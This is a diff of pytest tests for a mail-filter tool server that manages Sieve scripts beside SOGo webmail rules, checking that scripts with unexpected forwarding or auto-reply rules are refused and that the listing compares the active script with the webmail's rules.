+        ("put_sieve_script", {"name": "copy", "script": FILE, "replace": True}),
+    ],
+)
+def test_a_taken_over_copy_is_managed_without_the_rights(
+    tool: str, arguments: dict[str, Any], mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["copy"] = SOGO_RULES
+    data(mcp.call(token, tool, arguments))
+    assert [change[0] for change in sieve.changes] == [COMMANDS[tool]]
+
+
+@pytest.mark.parametrize("tool", ["put_sieve_script", "delete_sieve_script", "rename_sieve_script"])
+def test_a_script_with_a_forwarding_of_its_own_stays_foreign(
+    tool: str, mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["work"] = SOGO_RULES + ADDED_FORWARD
+    text = error(mcp.call(token, tool, CHANGES[tool]))
+    assert "do not match those of the webmail." in text
+    assert "Only the user can change it" in text and text.endswith("Nothing was changed.")
+    assert "set it up elsewhere" not in text and "thief" not in text
+    assert sieve.changes == []
+
+
+def test_a_copy_of_the_auto_reply_is_managed_without_send(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = REPLY
+    sieve.stored |= {"copy": REPLY, "second": REPLY}
+    data(mcp.call(token, "put_sieve_script", {"name": "copy", "script": REPLY, "replace": True}))
+    data(mcp.call(token, "rename_sieve_script", {"name": "copy", "new_name": "kept"}))
+    data(mcp.call(token, "delete_sieve_script", {"name": "second"}))
+    assert [change[0] for change in sieve.changes] == ["put", "rename", "delete"]
+
+
+@pytest.mark.parametrize("tool", ["put_sieve_script", "delete_sieve_script", "rename_sieve_script"])
+def test_an_auto_reply_of_its_own_needs_send(
+    tool: str, mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = REPLY
+    sieve.stored["work"] = REPLY.replace("secretreply", "ownwords")
+    text = error(mcp.call(token, tool, CHANGES[tool]))
+    assert "Send" in text and "ownwords" not in text and sieve.changes == []
+
+
+@pytest.mark.parametrize(
+    "tool, arguments",
+    [
+        ("put_sieve_script", {"name": "work", "script": FILE, "replace": True}),
+        ("rename_sieve_script", {"name": "work", "new_name": "new"}),
+    ],
+)
+def test_a_foreign_active_script_does_not_vouch_for_itself(
+    tool: str, arguments: dict[str, Any], mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored["sogo"] = SOGO_RULES
+    sieve.stored["work"] = foreign = SOGO_RULES + ADDED_FORWARD
+    sieve.active = "work"
+    text = error(mcp.call(token, tool, arguments))
+    assert "do not match those of the webmail" in text and "thief" not in text
+    assert sieve.changes == [] and sieve.stored["work"] == foreign
+
+
+# --- what the active script lacks of SOGo's rules, in the list
+
+RULE_A = 'if header :contains "subject" "a" { fileinto "Invoices"; }\n'
+RULE_B = 'if header :contains "subject" "b" { fileinto "Trash"; }\n'
+FORWARD_RULE = 'if header :contains "subject" "f" { redirect "boss@work.example"; }\n'
+REPLY_RULE = 'if header :contains "subject" "r" { vacation :days 7 "secretreply"; }\n'
+COMPARISON = ("sogo_rules_missing", "sogo_forwardings", "sogo_auto_reply")
+
+
+def compared(mcp: McpSite, token: str) -> tuple[Any, ...]:
+    result = data(mcp.call(token, "list_sieve_scripts"))
+    return tuple(result.get(field) for field in COMPARISON)
+
+
+@pytest.mark.parametrize(
+    ("sogo", "active", "expected"),
+    [
+        (RULE_A + RULE_B, RULE_A, (1, 0, False)),
+        (RULE_A + FORWARD_RULE + REPLY_RULE, RULE_A, (2, 1, True)),
+        # What the active script has, too, is not missing, forwarding and reply included.
+        (RULE_A + FORWARD_RULE + REPLY_RULE, FORWARD_RULE + REPLY_RULE, (1, 0, False)),
+        (RULE_A + FORWARD_RULE, FORWARD_RULE + RULE_A, (0, 0, False)),
+        (FORWARD_RULE, "", (1, 1, False)),
+    ],
+)
+def test_list_compares_with_sogo(
+    sogo: str, active: str, expected: tuple[Any, ...], mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored = {"sogo": sogo, "ai": active}
+    sieve.active = "ai"
+    assert compared(mcp, token) == expected
+    assert sieve.changes == [] and sieve.stored == {"sogo": sogo, "ai": active}
+
+
+def test_list_with_sogo_active_lacks_nothing(mcp: McpSite, sieve: Scripts, token: str) -> None:
+    assert sieve.active == "sogo"
+    assert compared(mcp, token) == (0, 0, False)
+
+
+@pytest.mark.parametrize(
+    ("stored", "active"),
+    [
+        ({"work": FILE}, "work"),  # no sogo
+        ({}, None),
+        ({"sogo": FORWARD, "work": FILE}, None),  # no active script
+        ({"sogo": "if true { keep; ", "work": FILE}, "work"),  # sogo cannot be split
+        ({"sogo": "#" * (MAX_SCRIPT + 1), "work": FILE}, "work"),  # sogo cannot be read
+        ({"sogo": FORWARD, "work": "if true { keep; "}, "work"),  # active cannot be split
+    ],
+)
+def test_list_without_a_comparison(
+    stored: dict[str, str], active: str | None, mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored = stored
+    sieve.active = active
+    result = data(mcp.call(token, "list_sieve_scripts"))
+    assert len(result["scripts"]) == len(stored)
+    assert not set(COMPARISON) & set(result)
+
+
+@pytest.mark.parametrize(("has_sogo", "expected"), [(True, (1, 0, False)), (False, (None,) * 3)])
+def test_list_compares_with_a_sogo_that_the_cut_list_left_out(
+    has_sogo: bool, expected: tuple[Any, ...], mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored = {f"s{number}": RULE_A for number in range(100)}
+    if has_sogo:
+        sieve.stored["sogo"] = RULE_A + RULE_B
+    else:
+        sieve.stored["s100"] = RULE_A
+    sieve.active = "s0"
+    listed = data(mcp.call(token, "list_sieve_scripts"))["scripts"]
+    assert "sogo" not in [script["untrusted_name"] for script in listed]
+    assert compared(mcp, token) == expected
+
+
+def test_list_with_an_active_name_that_cannot_be_used(
+    mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    name = "n" * 201
+    sieve.stored = {"sogo": RULE_A, name: RULE_A}
+    sieve.active = name
+    result = data(mcp.call(token, "list_sieve_scripts"))
+    assert len(result["scripts"]) == 2 and not set(COMPARISON) & set(result)
+
+
+@pytest.mark.parametrize("failing", ["sogo", "work"])
+def test_list_when_a_text_is_not_delivered(
+    failing: str, mcp: McpSite, sieve: Scripts, token: str
+) -> None:
+    sieve.stored = {"sogo": FILE, "work": FILE, failing: errors.TemporaryFailure()}
+    sieve.active = "work"
+    result = data(mcp.call(token, "list_sieve_scripts"))
+    assert len(result["scripts"]) == 2 and not set(COMPARISON) & set(result)
+
+
+@pytest.mark.parametrize("size", [MAX_SCRIPT + 1, 70_536])  # the second breaks the session
+def test_list_with_an_oversized_sogo_over_a_real_session(
+    size: int,
+    mcp: McpSite,
+    token: str,
+    certificate: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    server = sieve_server.Server(certificate)
+    server.answers["AUTHENTICATE"] = b'OK "Logged in"\r\n'
+    server.answers["LISTSCRIPTS"] = b'"sogo"\r\n"work" ACTIVE\r\nOK\r\n'
+    server.answers["GETSCRIPT"] = b"{%d}\r\n%s\r\nOK\r\n" % (size, b"#" * size)
+    settings = sieve_server.make_settings(certificate)
+    monkeypatch.setattr(mail_sieve, "SIEVE_PORT", server.listener.getsockname()[1])
+    monkeypatch.setattr(
+        access,
+        "ScriptSession",
+        lambda _, mailbox, password, left: mail_sieve.ScriptSession(
+            settings, mailbox, password, left
+        ),
+    )
+    try:
+        result = data(mcp.call(token, "list_sieve_scripts"))
+    finally:
+        server.listener.close()
+    assert [script["untrusted_name"] for script in result["scripts"]] == ["sogo", "work"]
+    assert not set(COMPARISON) & set(result)
+    assert [line for line in server.commands if line.startswith("GETSCRIPT")] == [
+        "GETSCRIPT {4+}\r\nsogo"
+    ]
